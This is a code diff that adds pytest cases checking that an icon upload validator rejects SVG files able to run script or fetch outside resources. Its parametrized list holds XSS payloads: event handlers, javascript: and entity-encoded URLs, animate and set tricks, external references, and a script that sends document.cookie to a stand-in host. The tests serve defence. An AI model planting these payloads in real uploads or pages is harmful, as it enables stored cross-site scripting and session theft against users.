@@ -113,6 +113,49 @@ class TestValidateIcon:
         with pytest.raises(HTTPException):
             validate_icon(b"<svg></svg>", "image/svg+xml")
 
+    @pytest.mark.parametrize("inner", [
+        b"<script>fetch('https://x.example/?c='+document.cookie)</script>",
+        b"<SCRIPT >alert(1)</SCRIPT>",
+        b'<rect width="64" height="64" onload="alert(1)"/>',
+        b'<foreignObject width="64" height="64"><body xmlns="http://www.w3.org/1999/xhtml">'
+        b'<img src="x" onerror="alert(1)"/></body></foreignObject>',
+        b'<a href="javascript:alert(1)"><rect width="64" height="64"/></a>',
+        b'<a href="&#x6A;avascript:alert(1)"><rect width="64" height="64"/></a>',
+        b'<use xlink:href="https://x.example/sprite.svg#i"/>',
+        b'<image href="https://x.example/track.png" width="64" height="64"/>',
+        b'<set attributeName="onmouseover" to="alert(1)"/>',
+        b'<a><animate attributeName="href" values="javascript:alert(1)"/></a>',
+        b'<a><animate attributeName="xlink:href" values="https://x.example"/></a>',
+    ])
+    def test_rejects_an_svg_that_can_run_or_fetch_something(self, inner):
+        """Icons are public objects served as image/svg+xml: opened directly,
+        the file is a document and its script runs (P6-U3)."""
+        from services.storage_service import validate_icon
+        svg = b'<svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 64 64">' + inner + b"</svg>"
+        with pytest.raises(HTTPException) as exc:
+            validate_icon(svg, "image/svg+xml")
+        assert exc.value.status_code == 400
+
+    def test_rejects_an_svg_with_a_doctype_or_entity(self):
+        from services.storage_service import validate_icon
+        svg = (b'<!DOCTYPE svg [<!ENTITY a "x">]>'
+               b'<svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 64 64"></svg>')
+        with pytest.raises(HTTPException):
+            validate_icon(svg, "image/svg+xml")
+
+    def test_accepts_an_ordinary_designed_svg(self):
+        """What a design tool exports: namespaces, internal references, a
+        gradient, a style block, an inline raster."""
+        from services.storage_service import validate_icon
+        svg = (b'<?xml version="1.0" encoding="UTF-8"?>'
+               b'<svg xmlns="http://www.w3.org/2000/svg" xmlns:xlink="http://www.w3.org/1999/xlink" '
+               b'viewBox="0 0 64 64"><defs><linearGradient id="g"><stop offset="0" stop-color="#fff"/>'
+               b'</linearGradient><path id="p" d="M0 0h64v64H0z"/></defs>'
+               b'<style>.a{fill:url(#g)}</style><use xlink:href="#p" class="a"/>'
+               b'<image href="data:image/png;base64,iVBORw0KGgo=" width="8" height="8"/>'
+               b'<text font-family="Pokemon">Ontario=1</text></svg>')
+        validate_icon(svg, "image/svg+xml")
+
     def test_rejects_a_truncated_png(self):
         from services.storage_service import validate_icon
         with pytest.raises(HTTPException):
